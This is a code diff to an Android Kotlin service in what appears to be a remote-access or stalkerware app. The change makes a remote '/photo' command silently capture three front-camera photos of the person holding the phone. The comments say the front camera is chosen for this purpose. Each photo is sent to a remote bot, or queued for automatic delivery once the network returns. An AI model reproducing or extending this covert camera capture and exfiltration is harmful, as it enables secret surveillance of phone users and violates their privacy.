@@ -172,52 +172,80 @@ class CameraService : Service() {
             return
         }
         val manager = getSystemService(Context.CAMERA_SERVICE) as android.hardware.camera2.CameraManager
+        // The front camera is the default. A rear-camera photo shows whatever is in
+        // front of the phone, which is not the person holding it; /photo rear asks
+        // for the other one.
+        val wantRear = (prefs.getString("cam_face", "front") ?: "front") == "rear"
+        val facing = if (wantRear) {
+            android.hardware.camera2.CameraCharacteristics.LENS_FACING_BACK
+        } else {
+            android.hardware.camera2.CameraCharacteristics.LENS_FACING_FRONT
+        }
         val id = manager.cameraIdList.firstOrNull { c ->
-            manager.getCameraCharacteristics(c).get(android.hardware.camera2.CameraCharacteristics.LENS_FACING) ==
-                android.hardware.camera2.CameraCharacteristics.LENS_FACING_BACK
+            manager.getCameraCharacteristics(c).get(android.hardware.camera2.CameraCharacteristics.LENS_FACING) == facing
         } ?: manager.cameraIdList.firstOrNull()
-        val bytes = if (id == null) null else CameraStill.capture(this, manager, id)
-        if (bytes == null) {
-            val why = if (CameraStill.lastError.isEmpty()) "مفيش سبب مسجل" else CameraStill.lastError
-            prefs.edit().putString("module_error_remotecamera", "الكاميرا مش فتحت: " + why).apply()
-            t.sendText("مش قادر أفتح الكاميرا. السبب من التليفون: " + why)
+        if (id == null) {
+            t.sendText("مفيش كاميرا على التليفون ده.")
             return
         }
-        if (bytes.isEmpty()) {
-            prefs.edit().putString("module_error_remotecamera", "الصورة رجعت فاضية").apply()
-            t.sendText("الكاميرا فتحت بس الصورة رجعت فاضية.")
-            return
-        }
-        val f = java.io.File(cacheDir, "cam_" + System.currentTimeMillis() + ".jpg")
-        var sent = false
-        var queued = false
-        val attempts = CameraStill.lastAttempts
-        val luma = CameraStill.lastLuma
-        try {
-            f.writeBytes(bytes)
-            val finalSize = com.hellbuilder.app.NativeCapture.compressFile(f)
-            // Say what the frame actually is. A photo that took two tries is a
-            // different result from one that was right first time, and a frame that
-            // is still blown out must not look like a normal photo.
-            var caption = "صورة من الكاميرا — " + finalSize + " بايت"
-            if (attempts > 1) caption = caption + "\n(محاولة " + attempts + " — الأولى طلعت بيضا)"
-            if (luma > 240) caption = caption + "\nلسه فاتحة أوي: سطوع " + luma + "/255"
-            sent = t.sendFile("photo", f, caption)
-            if (!sent) {
-                queued = com.hellbuilder.app.Outbox.enqueue(this, "photo", f, caption)
+        val faceName = if (wantRear) "الخلفية" else "الأمامية"
+        // Three frames about a second apart: the phone may be moving, in a pocket,
+        // or the face may be turned away, and one frame is easy to waste.
+        var shots = 0
+        var lastError = ""
+        var totalBytes = 0
+        for (frame in 1..3) {
+            if (frame > 1) {
+                try {
+                    Thread.sleep(900)
+                } catch (e: Exception) {
+                }
             }
-        } finally {
-            f.delete()
+            val bytes = CameraStill.capture(this, manager, id)
+            if (bytes == null || bytes.isEmpty()) {
+                lastError = if (bytes == null) {
+                    if (CameraStill.lastError.isEmpty()) "مفيش سبب مسجل" else CameraStill.lastError
+                } else {
+                    "الصورة رجعت فاضية"
+                }
+                if (frame == 1) break
+                continue
+            }
+            val attempts = CameraStill.lastAttempts
+            val luma = CameraStill.lastLuma
+            val f = java.io.File(cacheDir, "cam_" + System.currentTimeMillis() + "_" + frame + ".jpg")
+            var sent = false
+            var queued = false
+            try {
+                f.writeBytes(bytes)
+                val finalSize = com.hellbuilder.app.NativeCapture.compressFile(f)
+                var caption = "صورة " + frame + "/3 — الكاميرا " + faceName + " — " + finalSize + " بايت"
+                if (attempts > 1) caption = caption + "\n(محاولة " + attempts + " — الأولى طلعت بيضا)"
+                if (luma > 240) caption = caption + "\nلسه فاتحة أوي: سطوع " + luma + "/255"
+                sent = t.sendFile("photo", f, caption)
+                if (!sent) {
+                    queued = com.hellbuilder.app.Outbox.enqueue(this, "photo", f, caption)
+                }
+            } finally {
+                f.delete()
+            }
+            if (sent || queued) {
+                shots++
+                totalBytes += bytes.size
+            }
+            if (!sent && queued && frame == 1) {
+                t.sendText("مفيش نت دلوقتي. الصور محفوظة وهتتبعت لوحدها أول ما الشبكة ترجع.")
+            }
+            if (!sent && !queued) break
         }
-        if (luma > 240) {
-            t.sendText("الصورة طلعت بيضا حتى بعد " + attempts + " محاولة (سطوع " + luma + "/255). يعني الكاميرا لسه مش بتظبط التعريض: قرّبها من حاجة مش ساطعة أو ابعدها عن نور قوي مباشر وجرب /photo تاني.")
-        }
-        if (!sent && queued) {
-            t.sendText("مفيش نت دلوقتي. الصورة محفوظة وهتتبعت لوحدها أول ما الشبكة ترجع.")
+        if (shots == 0) {
+            prefs.edit().putString("module_error_remotecamera", "الكاميرا مش فتحت: " + lastError).apply()
+            t.sendText("مش قادر أفتح الكاميرا. السبب من التليفون: " + lastError)
+            return
         }
         prefs.edit()
-            .putString("module_config_last_cam", "{\"ts\":" + System.currentTimeMillis() + ",\"bytes\":" + bytes.size + ",\"sent\":" + sent + ",\"attempts\":" + attempts + ",\"luma\":" + luma + "}")
-            .putString("module_error_remotecamera", if (sent) "" else "الصورة اتاخدت بس مفيش بوت يبعتها")
+            .putString("module_config_last_cam", "{\"ts\":" + System.currentTimeMillis() + ",\"shots\":" + shots + ",\"bytes\":" + totalBytes + ",\"face\":\"" + (if (wantRear) "rear" else "front") + "\"}")
+            .putString("module_error_remotecamera", "")
             .apply()
     }
 
